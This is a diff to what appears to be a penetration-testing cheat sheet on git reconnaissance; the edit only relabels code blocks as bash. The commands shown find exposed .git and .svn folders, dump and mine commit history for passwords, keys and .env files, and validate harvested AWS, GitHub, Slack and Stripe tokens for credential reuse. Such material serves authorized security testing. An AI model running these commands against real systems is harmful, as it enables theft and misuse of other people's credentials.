@@ -40,25 +40,25 @@ Git reconnaissance examines repository files and history for information omitted
 <summary>Detecting an Exposed .git</summary>
 
 {% code title="Inspect the body, not just the status — soft 404s return 200" overflow="wrap" %}
-```text
+```bash
 curl -s -o /dev/null -w "%{http_code}" https://example.com/.git/HEAD
 ```
 {% endcode %}
 
 {% code title="Reveals where the real source lives" overflow="wrap" %}
-```text
+```bash
 curl -s https://example.com/.git/config
 ```
 {% endcode %}
 
 {% code title="Goldmine of object hashes + author PII" overflow="wrap" %}
-```text
+```bash
 curl -s https://example.com/.git/logs/HEAD
 ```
 {% endcode %}
 
 {% code title="Directory listing enabled = trivial dump" overflow="wrap" %}
-```text
+```bash
 curl -s https://example.com/.git/ | grep -i 'index of'
 ```
 {% endcode %}
@@ -70,13 +70,13 @@ nuclei -u https://example.com -t http/exposures/configs/git-config.yaml
 {% endcode %}
 
 {% code title="Pair with subdomain enumeration output" overflow="wrap" %}
-```text
+```bash
 for h in $(cat hosts.txt); do echo -n "$h "; curl -sk -o /dev/null -w "%{http_code}\n" "https://$h/.git/HEAD"; done
 ```
 {% endcode %}
 
 {% code title="Don&#x27;t forget non-git VCS metadata" overflow="wrap" %}
-```text
+```bash
 curl -s https://example.com/.svn/wc.db -o wc.db && sqlite3 wc.db 'select local_relpath from NODES;'
 ```
 {% endcode %}
@@ -118,19 +118,19 @@ cd loot && git checkout -- . && git status
 {% endcode %}
 
 {% code title="Unreferenced objects = deleted secrets" overflow="wrap" %}
-```text
+```bash
 git fsck --full --unreachable --dangling
 ```
 {% endcode %}
 
 {% code title="Read objects directly when checkout is broken" overflow="wrap" %}
-```text
+```bash
 git cat-file -p <blob-sha>
 ```
 {% endcode %}
 
 {% code title="Index-driven recovery without listing" overflow="wrap" %}
-```text
+```bash
 curl -s https://example.com/.git/index | git ls-files --stage --debug || python3 -c "import dulwich"
 ```
 {% endcode %}
@@ -142,43 +142,43 @@ curl -s https://example.com/.git/index | git ls-files --stage --debug || python3
 <summary>Mining Commit History for Secrets</summary>
 
 {% code title="HEAD is clean ≠ history is clean" overflow="wrap" %}
-```text
+```bash
 git log --all --full-history -p | grep -iE 'password|secret|api[_-]?key|token|aws_'
 ```
 {% endcode %}
 
 {% code title="Locate the add/remove commit precisely" overflow="wrap" %}
-```text
+```bash
 git log -p -S 'AKIA' --all
 ```
 {% endcode %}
 
 {% code title="Deleted sensitive files are still in objects" overflow="wrap" %}
-```text
+```bash
 git log --all --diff-filter=D --name-only | grep -iE '\.env|\.pem|id_rsa|credentials|config\.(json|yml)'
 ```
 {% endcode %}
 
 {% code title="Time-travel to the file&#x27;s leaked state" overflow="wrap" %}
-```text
+```bash
 git show <sha>:path/to/.env
 ```
 {% endcode %}
 
 {% code title="Full object-to-path inventory" overflow="wrap" %}
-```text
+```bash
 git rev-list --objects --all | grep -iE '\.env|\.pem|\.pfx|\.kdbx|backup'
 ```
 {% endcode %}
 
 {% code title="Rewrites frequently leave the original behind" overflow="wrap" %}
-```text
+```bash
 git for-each-ref --format='%(refname)' | grep -E 'stash|original|backup' ; git stash list
 ```
 {% endcode %}
 
 {% code title="History doubles as a people-and-email dump" overflow="wrap" %}
-```text
+```bash
 git log --all --source --remotes --pretty=format:'%h %an <%ae> %s'
 ```
 {% endcode %}
@@ -238,37 +238,37 @@ site:gist.github.com "example.com" password
 <summary>Automated Secret Scanning — gitleaks &amp; TruffleHog</summary>
 
 {% code title="Scans all of history by default" overflow="wrap" %}
-```text
+```bash
 gitleaks detect --source ./loot --report-format json --report-path gitleaks.json
 ```
 {% endcode %}
 
 {% code title="Cover all branches + verbose triage" overflow="wrap" %}
-```text
+```bash
 gitleaks detect --source . --log-opts="--all --full-history" -v
 ```
 {% endcode %}
 
 {% code title="Verification = active keys, not dead strings" overflow="wrap" %}
-```text
+```bash
 trufflehog git file://./loot --only-verified
 ```
 {% endcode %}
 
 {% code title="Org-wide scan, no local clone needed" overflow="wrap" %}
-```text
+```bash
 trufflehog github --org=exampleorg --only-verified --json
 ```
 {% endcode %}
 
 {% code title="Bound the scan for large repos" overflow="wrap" %}
-```text
+```bash
 trufflehog git file://. --since-commit HEAD~50 --branch main
 ```
 {% endcode %}
 
 {% code title="Scan loose files, not a repo" overflow="wrap" %}
-```text
+```bash
 gitleaks detect --source . --no-git
 ```
 {% endcode %}
@@ -280,7 +280,7 @@ noseyparker scan ./loot && noseyparker report
 {% endcode %}
 
 {% code title="Mirrors common pre-commit defenses" overflow="wrap" %}
-```text
+```bash
 git secrets --scan-history
 ```
 {% endcode %}
@@ -292,37 +292,37 @@ git secrets --scan-history
 <summary>Validating &amp; Weaponizing Found Secrets</summary>
 
 {% code title="Set the key in ~/.aws/credentials as [loot]" overflow="wrap" %}
-```text
+```bash
 aws sts get-caller-identity --profile loot
 ```
 {% endcode %}
 
 {% code title="Response header reveals token scopes" overflow="wrap" %}
-```text
+```bash
 curl -s https://api.github.com/user -H "Authorization: Bearer ghp_xxxx"
 ```
 {% endcode %}
 
 {% code title="Maps the token to a workspace" overflow="wrap" %}
-```text
+```bash
 curl -s https://slack.com/api/auth.test -d token=xoxb-xxxx
 ```
 {% endcode %}
 
 {% code title="sk_live_ = production payments access" overflow="wrap" %}
-```text
+```bash
 curl -s https://api.stripe.com/v1/account -u sk_live_xxxx:
 ```
 {% endcode %}
 
 {% code title="Offload validation to TruffleHog detectors" overflow="wrap" %}
-```text
+```bash
 trufflehog --help | grep -A2 detectors  # 800+ verifiers built in
 ```
 {% endcode %}
 
 {% code title="Leaked secrets feed credential reuse" overflow="wrap" %}
-```text
+```bash
 jq -r '.foundSecrets[].secret' gitleaks.json | sort -u > secrets.txt
 ```
 {% endcode %}
